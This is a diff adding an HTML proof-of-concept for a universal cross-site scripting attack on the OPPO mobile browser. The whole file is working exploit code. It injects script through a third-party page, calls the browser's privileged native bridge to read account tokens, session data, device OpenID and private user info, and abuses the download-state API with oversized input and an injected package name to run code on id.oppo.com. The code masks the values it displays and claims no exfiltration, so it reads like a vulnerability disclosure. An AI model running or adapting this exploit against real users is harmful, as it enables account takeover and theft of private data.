@@ -1,0 +1,195 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>OPPO Browser UXSS Escalated PoC</title>
+</head>
+<body>
+<script>
+const stage2 = [
+  "(()=>{",
+  "if(window.__poc||document.domain!=`id.oppo.com`)return;",
+  "window.__poc=1;",
+  "const packet=JSON.parse(decodeURIComponent(location.hash.slice(1)));",
+  "const native=packet.evidence||{};",
+  "const slash=String.fromCharCode(47);",
+  "const esc=v=>String(v==null?``:v).replaceAll(`&`,`&amp;`).replaceAll(`<`,`&lt;`).replaceAll(`>`,`&gt;`);",
+  "const mask=v=>{v=String(v==null?``:v);return v.length<9?`***`:v.slice(0,4)+`***`+v.slice(-4)};",
+  "const dumpStorage=s=>{try{const a=[];for(let i=0;i<s.length;i++){const k=s.key(i);a.push(esc(k)+` = `+esc(mask(s.getItem(k))))}return a.length?a.join(`<br>`):`(empty)`}catch(e){return `blocked: `+esc(e.name)}};",
+  "const dumpCookie=()=>{try{if(!document.cookie)return `(empty or HttpOnly)`;return document.cookie.split(`; `).map(x=>{const i=x.indexOf(`=`);return esc(i<0?x:x.slice(0,i))+` = `+esc(mask(i<0?``:x.slice(i+1)))}).join(`<br>`)}catch(e){return `blocked: `+esc(e.name)}};",
+  "const findName=(v,d=0)=>{if(d>5||v==null)return null;if(Array.isArray(v)){for(const x of v){const r=findName(x,d+1);if(r)return r}return null}if(typeof v!=`object`)return null;for(const k of Object.keys(v)){const n=k.toLowerCase().replaceAll(`_`,``).replaceAll(`-`,``);if([`displayname`,`nickname`,`nick`,`username`,`accountname`,`name`].includes(n)&&v[k])return v[k]}for(const k of Object.keys(v)){const r=findName(v[k],d+1);if(r)return r}return null};",
+  "const targetDisplay=()=>{const make=(raw,route)=>{const v=String(raw==null?``:raw).replace(/\\s+/g,` `).trim();if(v.length<2||v.length>160)return null;return{readable:true,valueLength:v.length,maskedValue:mask(v),route}};const selectors=[`input[name*=display i]`,`input[id*=display i]`,`input[name*=nick i]`,`input[id*=nick i]`,`input[name*=username i]`,`input[id*=username i]`,`input[name*=account i]`,`input[id*=account i]`,`[data-testid*=display i]`,`[data-testid*=nick i]`,`[class*=display-name i]`,`[class*=nickname i]`,`[class*=user-name i]`,`[class*=account-name i]`];for(const s of selectors){for(const el of document.querySelectorAll(s)){const r=make(el.value||el.textContent,`target DOM: `+s);if(r)return r}}for(const el of Array.from(document.querySelectorAll(`label,dt,span,p,div`)).slice(0,900)){const label=String(el.textContent||``).replace(/\\s+/g,` `).trim();if(!/^(display name|nama tampilan|nickname|nama panggilan|user name|account name|nama akun)$/i.test(label))continue;const related=el.getAttribute(`for`)?document.getElementById(el.getAttribute(`for`)):null;const sibling=el.nextElementSibling;const r=make(related&&(related.value||related.textContent),`target DOM labelled field`)||make(sibling&&(sibling.value||sibling.textContent),`target DOM labelled sibling`);if(r)return r}for(const pair of [[localStorage,`target localStorage`],[sessionStorage,`target sessionStorage`]]){try{for(let i=0;i<pair[0].length;i++){const k=pair[0].key(i);if(!/(?:display|nick|user|account|profile|member|name|info)/i.test(k))continue;const raw=pair[0].getItem(k);let found=null;try{found=findName(JSON.parse(raw))}catch(e){if(/(?:display|nick|username|accountname|name)/i.test(k))found=raw}const r=make(found,pair[1]+`: `+k);if(r)return r}}catch(e){}}return{readable:true,valueLength:0,maskedValue:null,route:`no populated display-name source on committed target`}};",
+  "const entry=e=>{if(!e)return `<span class=no>unavailable<${slash}span>`;const s=e.readable?(e.valueLength?`readable`:`empty`):`blocked`;const c=e.readable?`ok`:`no`;let v=e.maskedValue;if(v&&typeof v==`object`)v=JSON.stringify(v);if(v===null||v===undefined||v===``)v=e.readable?`empty in this source`:`not accessible`;return `<span class=${c}>${esc(s)}<${slash}span><span class=meta> length ${esc(e.valueLength||0)}<${slash}span><div class=value>${esc(v)}<${slash}div><div class=route>${esc(e.route||e.error||``)}<${slash}div>`};",
+  "alert(document.domain);",
+  "const display=findName(native.privateUserInfo&&native.privateUserInfo.maskedValue)||findName(native.userInfo&&native.userInfo.maskedValue);",
+  "const displayEntry=display?{readable:true,valueLength:String(display).length,maskedValue:display,route:`masked native user-info`}:targetDisplay();",
+  "const rows=[",
+    "[`Executing origin`,esc(location.origin)],",
+    "[`document.domain`,esc(document.domain)],",
+    "[`Original title`,esc(document.title)],",
+    "[`OPPO login state`,entry(native.browserLoginState)],",
+    "[`OPPO display name`,entry(displayEntry)],",
+    "[`OPPO account token`,entry(native.accountToken)],",
+    "[`OPPO device OpenID`,entry(native.deviceOpenId)],",
+    "[`OPPO browser session`,entry(native.session)],",
+    "[`OPPO private user info`,entry(native.privateUserInfo)],",
+    "[`OPPO user info`,entry(native.userInfo)],",
+    "[`Android version`,entry(native.androidVersion)],",
+    "[`Native user agent`,entry(native.nativeUserAgent)],",
+    "[`JS-accessible cookies`,dumpCookie()],",
+    "[`localStorage`,dumpStorage(localStorage)],",
+    "[`sessionStorage`,dumpStorage(sessionStorage)],",
+    "[`Navigator user agent`,esc(navigator.userAgent)]",
+  "];",
+  "const table=rows.map(r=>`<tr><th>${r[0]}<${slash}th><td>${r[1]}<${slash}td><${slash}tr>`).join(``);",
+  "const html=`<!doctype html><meta charset=utf-8><meta name=viewport content=\"width=device-width,initial-scale=1\"><title>UXSS Confirmed<${slash}title><style>*{box-sizing:border-box}body{margin:0;background:#07111f;color:#e8f0ff;font:15px system-ui,sans-serif;padding:20px}.card{max-width:980px;margin:auto;background:#101d30;border:1px solid #29415f;border-radius:18px;overflow:hidden;box-shadow:0 20px 60px #0008}.head{padding:24px;background:linear-gradient(135deg,#8b1e2d,#d13c4d)}h1{margin:0 0 8px;font-size:25px}.badge{display:inline-block;margin-top:12px;padding:6px 11px;border-radius:999px;background:#063;color:#bfffd5;font-weight:700}table{width:100%;border-collapse:collapse}th,td{padding:13px 15px;vertical-align:top;border-top:1px solid #29415f;text-align:left;word-break:break-word}th{width:225px;color:#8fb8ef}.ok{color:#75f0a7;font-weight:700}.no{color:#ff9bab;font-weight:700}.meta,.route{color:#8fa4bf;font-size:12px}.value{margin-top:5px;color:#ffd479;font-family:ui-monospace,monospace}.note{padding:18px;color:#9db0c8;background:#0b1728}<${slash}style><main class=card><section class=head><h1>UXSS Confirmed - OPPO Account / Device Impact<${slash}h1><div>Target-origin execution followed by locally rendered, pre-masked bridge evidence.<${slash}div><span class=badge>alert(document.domain) executed<${slash}span><${slash}section><table>${table}<${slash}table><div class=note>No webhook or exfiltration. Raw secrets are never rendered. Empty/blocked fields are reported honestly; HttpOnly cookies remain protected from JavaScript.<${slash}div><${slash}main>`;",
+  "document.open();document.write(html);document.close();",
+  "})();"
+].join("");
+
+const injected =
+  "',document.domain==`id.oppo.com`&&!window.__poc&&" +
+  "eval(JSON.parse(decodeURIComponent(location.hash.slice(1))).code));" +
+  "function oppoDownload(){};void('";
+
+const inner = `(() => {
+  const stage2 = ${JSON.stringify(stage2)};
+  const injected = ${JSON.stringify(injected)};
+
+  const maskScalar = value => {
+    if (value === null || value === undefined || value === "") return value;
+    if (typeof value === "boolean" || typeof value === "number") return value;
+    const text = String(value);
+    if (text.length <= 2) return "**";
+    if (text.length <= 8) return text.slice(0, 1) + "***" + text.slice(-1);
+    return text.slice(0, 4) + "********" + text.slice(-4);
+  };
+
+  const maskStructured = (value, depth = 0) => {
+    if (depth > 5) return "[redacted-depth-limit]";
+    if (value === null || value === undefined || typeof value === "boolean" ||
+        typeof value === "number") return value;
+    if (Array.isArray(value)) return value.map(item => maskStructured(item, depth + 1));
+    if (typeof value === "object") {
+      const masked = {};
+      Object.keys(value).forEach(key => { masked[key] = maskStructured(value[key], depth + 1); });
+      return masked;
+    }
+    if (typeof value === "string") {
+      try {
+        const parsed = JSON.parse(value);
+        if (parsed && typeof parsed === "object") return maskStructured(parsed, depth + 1);
+      } catch (_) {}
+    }
+    return maskScalar(value);
+  };
+
+  const unwrap = raw => {
+    let value = raw;
+    for (let depth = 0; depth < 3 && typeof value === "string"; depth++) {
+      try { value = JSON.parse(value); } catch (_) { break; }
+    }
+    if (value && typeof value === "object" && typeof value.code === "number") {
+      if (value.code !== 0) throw new Error("bridge response denied");
+      return value.data;
+    }
+    return value;
+  };
+
+  const capture = (route, callback) => {
+    try {
+      const raw = callback();
+      const value = raw === undefined ? null : unwrap(raw);
+      return { readable: true, route, valueLength: value == null ? 0 : String(value).length,
+        maskedValue: maskStructured(value) };
+    } catch (error) {
+      return { readable: false, route, valueLength: 0, maskedValue: null,
+        error: error && error.name ? error.name : "Error" };
+    }
+  };
+
+  const readDirect = (objectName, methodName) => capture(objectName + "." + methodName, () => {
+    const host = window[objectName];
+    if (!host || typeof host[methodName] !== "function") throw new Error("method unavailable");
+    return host[methodName]();
+  });
+
+  const readProxy = method => capture("bridgeProxy.newCall(" + method + ")", () => {
+    if (!window.bridgeProxy || typeof bridgeProxy.newCall !== "function") {
+      throw new Error("bridgeProxy unavailable");
+    }
+    return bridgeProxy.newCall(method, "{}", "");
+  });
+
+  const preferReadable = (primary, fallback) => primary && primary.readable
+    ? primary
+    : fallback;
+
+  const collectMaskedEvidence = () => ({
+    collectedOn: location.origin,
+    browserLoginState: readDirect("BrowserPriv", "isLogin"),
+    session: readDirect("BrowserPriv", "getSession"),
+    privateUserInfo: preferReadable(
+      readProxy("BrowserPriv.getPrivateUserInfoImmediately"),
+      readDirect("BrowserPriv", "getPrivateUserInfoImmediately")
+    ),
+    userInfo: readDirect("BrowserPriv", "getUserInfoImmediately"),
+    androidVersion: readDirect("BrowserPriv", "getAndroidVersion"),
+    nativeUserAgent: readDirect("BrowserPriv", "getUserAgent"),
+    accountToken: readProxy("BridgeCommonApi.getToken"),
+    deviceOpenId: readProxy("BridgeCommonApi.getOpenId")
+  });
+
+  const warm = document.createElement("link");
+  warm.rel = "prefetch";
+  warm.href = "https://id.oppo.com/v3/user-center/profile/personal-info?language=id-ID";
+  document.head.appendChild(warm);
+  fetch("https://id.oppo.com/v3/user-center/profile/personal-info?language=id-ID", {
+    mode: "no-cors",
+    cache: "force-cache"
+  }).catch(() => {});
+
+  setTimeout(() => {
+    const evidence = collectMaskedEvidence();
+    const packet = encodeURIComponent(JSON.stringify({ code: stage2, evidence }));
+    const target =
+      "https://id.oppo.com/v3/user-center/profile/personal-info?language=id-ID#" + packet;
+
+    BrowserPriv.queryDownloadState(
+      '[{"pkg":"seed","url":"https://id.oppo.com/escalated-oppo-seed.apk"}]'
+    );
+    const pressure = '["x"' + ',"x"'.repeat(400000) + ']';
+    BrowserPriv.queryDownloadState(pressure);
+    BrowserPriv.queryDownloadState(pressure);
+    BrowserPriv.queryDownloadState(pressure);
+
+    setTimeout(() => {
+      const jsons = [0, 1, 2].map(i => JSON.stringify({
+        pkg: injected,
+        url: "https://id.oppo.com/escalated-oppo-" + i + ".apk"
+      }));
+      jsons.forEach(json => BrowserPriv.download(json));
+      addEventListener("unload", () => {
+        for (const json of jsons) {
+          for (let i = 0; i < 10; i++) BrowserPriv.onSync(json, 4);
+        }
+        const end = performance.now() + 800;
+        while (performance.now() < end) {}
+      });
+      location.replace(target);
+    }, 200);
+  }, 1500);
+})();`;
+
+const jsv =
+  '"><\/script><script>eval(atob("' + btoa(inner) +
+  '"))<\/script><script src="';
+
+location.replace(
+  'https://cdn.gamifyspace.com/tml/ecRealCashOutPh.html#' +
+  encodeURIComponent(JSON.stringify({jsv}))
+);
+</script>
+</body>
+</html>
